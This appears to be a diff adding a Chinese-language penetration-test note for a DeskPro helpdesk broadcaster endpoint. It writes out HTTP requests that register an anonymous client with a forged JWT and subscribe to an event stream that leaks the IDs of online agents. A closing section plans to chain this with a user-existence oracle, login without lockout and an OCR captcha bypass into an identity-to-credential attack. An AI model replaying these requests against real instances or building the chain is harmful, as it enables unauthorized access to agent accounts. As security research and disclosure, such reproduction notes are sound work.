@@ -1,0 +1,30 @@
+## 复现（HTTP）
+1) 签发匿名 client（jwt 可任意伪造）：
+POST /sys/services/broadcaster/connect
+Content-Type: application/json
+
+{"jwt":"faketoken","reconnectClient":null,"lastEventId":null}
+
+=> 200 {"ok":true,"clientId":"<uuid>","auth":"<32chr>","clientUri":"https://<host>/sys/services/broadcaster/<clientId>--<auth>","userId":null,"userInfo":null,"channels":[]}
+   并 Set-Cookie: app_bc_device_ident
+
+2) 订阅 SSE（无 Cookie）：
+GET /sys/services/broadcaster/<clientId>--<auth>/events?clientId=<clientId>&auth=<auth>
+=> 200 Content-Type: text/event-stream
+   9s 内收到：
+   event: internal:connect-okay  data {"maxTime":50}
+   event: internal:beat          data {"beatInterval":10,"buildId":"...","channelIds":["internal:<clientId>"]}
+   event: internal:taskrouter-worker:did-poll  data []
+   event: deskpro:message        data {"data":{"online":[2,13,14]},"channelId":"agent-interface","eventType":"agent-online-status"}
+
+3) join（需服务端签发 channel token，普通/ticket 名无效）：
+POST /sys/services/broadcaster/<clientId>--<auth>/join
+{"channels":["ticket:1"]} => 200 {"ok":true,"joined":[]}
+
+## 判据/差异
+- 随机服务名 /sys/services/<random>/ => 404 18B text/plain "Service not found"
+- /sys/services/blobs/ => 406 39B JSON {"message":"Unsupported Accept header"}（已知服务）
+- /sys/services/broadcaster/ => 6659-6684B HTML 404（由 DeskPro PHP/Symfony 前端控制器处理，而非 Fastify /sys/services 内核）
+
+## 价值
+匿名获取在线坐席 Person ID → 结合 two-factor/skip 的 Person 存在性 oracle 与 agent 登录（无锁定 + DpCaptcha OCR 可绕）构成「身份→凭据」链；长采样可能泄露更多事件类型（工单/分配/消息）。
